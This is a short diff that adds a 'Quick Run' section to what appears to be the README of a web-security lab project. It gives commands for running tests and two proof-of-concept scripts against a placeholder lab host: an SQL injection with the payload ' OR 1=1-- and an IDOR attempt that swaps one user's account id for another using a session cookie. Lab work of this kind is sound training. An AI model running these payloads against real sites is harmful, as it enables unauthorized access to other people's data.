@@ -34,3 +34,11 @@
 
 # python -m pytest -v
 
+
+## Quick Run
+
+```cmd
+pytest -v
+python poc\sqli_poc.py --url "https://LAB-HOST/filter" --param "category" --payload "' OR 1=1--"
+python poc\idor_poc.py --url "https://LAB-HOST/account?id={id}" --own-id "wiener" --target-id "carlos" --cookie "session=COOKIE"
+```
